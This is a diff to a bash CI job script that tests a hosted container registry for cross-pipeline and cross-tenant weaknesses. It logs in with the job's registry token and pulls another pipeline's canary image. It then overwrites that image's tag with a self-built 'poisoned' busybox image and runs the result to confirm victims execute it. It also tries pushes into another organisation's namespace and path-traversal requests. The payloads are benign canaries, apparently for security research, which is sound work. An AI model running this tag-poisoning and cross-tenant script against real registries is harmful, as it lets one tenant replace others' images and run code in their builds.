@@ -1,6 +1,6 @@
 #!/usr/bin/env bash
 # Lane: internal container registry — A2 CROSS-PIPELINE job (org A, second pipeline, same hosted cluster).
-# Pulls A1's canary, overwrites its tag, then re-reads to prove tag poisoning. Canary only.
+# Pulls A1's canary, overwrites its tag, re-reads it. Canary only.
 set +e
 say() { echo; echo "### $*"; }
 req() {
@@ -9,12 +9,13 @@ req() {
   c=$(curl -sS -m 20 -o /tmp/r.body -w '%{http_code}' "$@")
   echo "[$label] code=$c body=$(head -c 320 /tmp/r.body 2>/dev/null | tr '\n' ' ')"
 }
-read_canary_from_image() { # $1 image ref -> prints canary.txt from the image without running it
+read_canary_from_image() {
   local img="$1" cid
   cid=$(docker create "$img" 2>/dev/null) || return 1
   docker export "$cid" 2>/dev/null | tar -xO ./canary.txt 2>/dev/null || docker export "$cid" 2>/dev/null | tar -xO canary.txt 2>/dev/null
   docker rm "$cid" >/dev/null 2>&1
 }
+run_image_cmd() { docker run --rm "$1" 2>&1 | head -3; }
 
 REG="${BUILDKITE_HOSTED_REGISTRY_URL:-}"; HOST="${REG%%/*}"; NS="${REG#*/}"
 TAG="${A_TAG:-}"; B_NS="${B_NS:-}"; B_TAG="${B_TAG:-}"
@@ -29,27 +30,38 @@ BASIC=$(printf 'token:%s' "$PW" | base64 -w0)
 echo "pw_sha12=$(printf %s "$PW" | sha256sum | cut -c1-12)"
 echo "pw_equals_workload=$([ "$PW" = "$T" ] && echo yes || echo no)"
 echo "auth_hosts=$(python3 -c 'import json;print(",".join(sorted(json.load(open("/tmp/nsc/.docker/config.json"))["auths"].keys())))' 2>/dev/null)"
-say "PROVIDER CLI: nsc registry list (read-only)"
-timeout 25 nsc registry list 2>&1 | head -25
-timeout 15 nsc registry describe --help 2>&1 | head -12
 printf '%s' "$PW" | docker login "$HOST" -u token --password-stdin >/dev/null 2>&1
 
+say "PROVIDER CLI: nsc registry list BEFORE any push in this job (tenant inventory?)"
+timeout 30 nsc registry list 2>&1 | head -30
+timeout 30 nsc registry list --output json 2>&1 | head -c 700; echo
+
 if [ -z "$TAG" ]; then say "NO A_TAG; abort"; exit 0; fi
+
+say "PROVIDER CLI: describe own image (and JSON fields)"
+timeout 30 nsc registry describe "zz-canary:$TAG" 2>&1 | head -20
+timeout 30 nsc registry describe --output json "zz-canary:$TAG" 2>&1 | head -c 800; echo
 
 say "CROSS-PIPELINE READ: pull A1's image by tag from a DIFFERENT pipeline"
 docker pull -q "$REG/zz-canary:$TAG" >/tmp/pull1.out 2>&1
 echo "A2_pull_A1_rc=$? out=$(tail -c 300 /tmp/pull1.out | tr '\n' ' ')"
 echo "A2_digest_before=$(docker inspect --format '{{index .RepoDigests 0}}' "$REG/zz-canary:$TAG" 2>/dev/null)"
 echo "A2_content_before=[$(read_canary_from_image "$REG/zz-canary:$TAG" | head -3 | tr '\n' '|')]"
+echo "A2_cmd_before=[$(run_image_cmd "$REG/zz-canary:$TAG" | tr '\n' '|')]"
 req a2_tags -H "Authorization: Basic $BASIC" "https://$HOST/v2/$NS/zz-canary/tags/list"
 
-say "CROSS-PIPELINE WRITE: overwrite A1's tag with a poisoned image"
-mkdir -p /root/canary/rootfs
-printf 'CANARY=POISONED_BY_A2 pipeline=%s build=%s at=%s\n' "$PIPE" "$BN" "$(date -u +%FT%TZ)" > /root/canary/rootfs/canary.txt
-printf '#!/bin/sh\necho CANARY_CMD_EXECUTED_FROM_A2_POISON\nexit 0\n' > /root/canary/rootfs/canary-cmd
-chmod +x /root/canary/rootfs/canary-cmd
-tar -C /root/canary/rootfs -cf /root/canary/rootfs.tar .
-cat /root/canary/rootfs.tar | docker import --change 'CMD ["/canary-cmd"]' - zz-poison:local >/dev/null 2>&1
+say "CROSS-PIPELINE WRITE: overwrite A1's tag with a poisoned busybox image"
+rm -rf /root/poison; mkdir -p /root/poison/rootfs
+printf 'CANARY=POISONED_BY_A2 pipeline=%s build=%s at=%s\n' "$PIPE" "$BN" "$(date -u +%FT%TZ)" > /root/poison/rootfs/canary.txt
+printf '#!/bin/sh\necho CANARY_CMD_EXECUTED_FROM_A2_POISON pipeline=%s build=%s\nexit 0\n' "$PIPE" "$BN" > /root/poison/rootfs/canary-cmd
+chmod +x /root/poison/rootfs/canary-cmd
+cat > /root/poison/Dockerfile <<'DOCKER'
+FROM busybox:latest
+COPY rootfs/ /
+CMD ["/canary-cmd"]
+DOCKER
+( cd /root/poison && docker build -q -t zz-poison:local . ) >/tmp/build.out 2>&1
+echo "poison_build_rc=$? out=$(tail -c 200 /tmp/build.out | tr '\n' ' ')"
 docker tag zz-poison:local "$REG/zz-canary:$TAG"
 docker push "$REG/zz-canary:$TAG" >/tmp/push2.out 2>&1
 echo "A2_overwrite_push_rc=$? out=$(tail -c 300 /tmp/push2.out | tr '\n' ' ')"
@@ -57,9 +69,11 @@ echo "A2_digest_after=$(docker inspect --format '{{index .RepoDigests 0}}' "$REG
 req a2_tags_after -H "Authorization: Basic $BASIC" "https://$HOST/v2/$NS/zz-canary/tags/list"
 
 say "VICTIM CONSUMPTION: fresh pull by tag after overwrite"
+docker rmi -f "$REG/zz-canary:$TAG" >/dev/null 2>&1
 docker pull -q "$REG/zz-canary:$TAG" >/tmp/pull2.out 2>&1
 echo "A2_repull_rc=$?"
 echo "A2_content_after=[$(read_canary_from_image "$REG/zz-canary:$TAG" | head -3 | tr '\n' '|')]"
+echo "A2_cmd_after=[$(run_image_cmd "$REG/zz-canary:$TAG" | tr '\n' '|')]"
 
 if [ -n "$B_NS" ] && [ -n "$B_TAG" ]; then
   say "CROSS-ORG: A credential -> B namespace $B_NS"
@@ -72,6 +86,10 @@ if [ -n "$B_NS" ] && [ -n "$B_TAG" ]; then
   docker push "$HOST/$B_NS/zz-xtenant-poison-a:$POISON_TAG" >/tmp/xtpushb.out 2>&1
   echo "A_push_to_B_ns_rc=$? out=$(tail -c 400 /tmp/xtpushb.out | tr '\n' ' ')"
   req xtenant_b_write_readback -H "Authorization: Basic $BASIC" "https://$HOST/v2/$B_NS/zz-xtenant-poison-a/tags/list"
+  say "PROVIDER CLI: cross-tenant describe attempts (read-only)"
+  echo "-- describe B full reference"; timeout 30 nsc registry describe "$B_NS/zz-canary:$B_TAG" 2>&1 | head -12
+  echo "-- describe own full reference"; timeout 30 nsc registry describe "$NS/zz-canary:$TAG" 2>&1 | head -12
+  echo "-- describe B by digest"; timeout 30 nsc registry describe "$B_NS/zz-canary@sha256:ce8aabcd2cf7d097fa563729b8db3a6de8058b5838ac3f1d7dc851cd9e297060" 2>&1 | head -12
   say "CROSS-ORG PATH TRAVERSAL A->B (raw and followed; GET only)"
   for p in \
     "/v2/$NS/../$B_NS/zz-canary/tags/list" \
